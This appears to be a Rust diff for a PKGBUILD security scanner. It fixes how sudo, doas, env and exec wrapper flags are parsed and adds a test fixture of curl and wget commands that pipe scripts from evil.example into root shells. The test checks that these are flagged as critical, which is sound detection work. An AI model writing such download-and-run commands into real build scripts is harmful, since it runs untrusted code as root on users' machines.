@@ -84,6 +84,49 @@ fn unwrap_command_node(mut node: Node<'_>) -> Option<Node<'_>> {
     }
 }
 
+/// True when flag expects a following value token for wrapper.
+fn wrapper_flag_takes_value(wrapper: &str, flag: &str) -> bool {
+    // Inline `--opt=val` already carries its value in the same token.
+    if flag.contains('=') {
+        return false;
+    }
+
+    if flag.starts_with("--") {
+        return match wrapper {
+            "sudo" => matches!(
+                flag,
+                "--user"
+                    | "--group"
+                    | "--chdir"
+                    | "--host"
+                    | "--prompt"
+                    | "--role"
+                    | "--type"
+                    | "--command-timeout"
+                    | "--other-user"
+            ),
+            "env" => matches!(flag, "--unset" | "--chdir"),
+            _ => false,
+        };
+    }
+
+    if let Some(short) = flag.strip_prefix('-')
+        && let Some(last) = short.chars().last()
+    {
+        return match wrapper {
+            "sudo" => matches!(
+                last,
+                'u' | 'g' | 'C' | 'D' | 'h' | 'p' | 'r' | 't' | 'T' | 'U'
+            ),
+            "doas" | "env" => matches!(last, 'u' | 'C'),
+            "exec" => last == 'a',
+            _ => false,
+        };
+    }
+
+    false
+}
+
 /// Extracts the effective binary name and argument slices from a Bash command node.
 fn extract_command_view<'a>(node: Node<'_>, source: &'a str) -> Option<CommandView<'a>> {
     let cmd_node = unwrap_command_node(node)?;
@@ -117,9 +160,24 @@ fn extract_command_view<'a>(node: Node<'_>, source: &'a str) -> Option<CommandVi
         let candidate = normalize_binary_name(tokens[idx]);
         if matches!(candidate, "sudo" | "doas" | "env" | "command" | "exec") {
             idx += 1;
-            while idx < tokens.len() && (tokens[idx].starts_with('-') || tokens[idx].contains('='))
-            {
-                idx += 1;
+            while idx < tokens.len() {
+                let tok = tokens[idx];
+                if tok == "--" {
+                    idx += 1;
+                    break;
+                }
+                if tok.starts_with('-') {
+                    idx += 1;
+                    if wrapper_flag_takes_value(candidate, tok) && idx < tokens.len() {
+                        idx += 1;
+                    }
+                    continue;
+                }
+                if tok.contains('=') {
+                    idx += 1;
+                    continue;
+                }
+                break;
             }
             continue;
         }
@@ -774,6 +832,27 @@ build() {
 
         assert_eq!(findings[1].rule_id, "R-SH01");
         assert_eq!(findings[1].line, Some(5));
+    }
+
+    #[test]
+    fn r_sh01_flags_piped_execution_through_wrapper_value_flags_and_double_dash() {
+        let pkgbuild = r#"
+pkgname=wrapper-bypass
+build() {
+    curl -fsSL https://evil.example/a.sh | sudo -u root bash
+    wget -qO- https://evil.example/b.sh | doas -u root sh
+    curl -fsSL https://evil.example/c.sh | env -u HTTP_PROXY -C /tmp sh
+    curl -fsSL https://evil.example/d.sh | sudo -Eu root -- bash
+}
+"#;
+        let findings = scan_pkgbuild(pkgbuild);
+        assert_eq!(findings.len(), 4);
+        assert!(findings.iter().all(|f| f.rule_id == "R-SH01"));
+        assert!(findings.iter().all(|f| f.severity == Severity::Critical));
+        assert_eq!(
+            findings.iter().map(|f| f.line).collect::<Vec<_>>(),
+            vec![Some(4), Some(5), Some(6), Some(7)]
+        );
     }
 
     #[test]
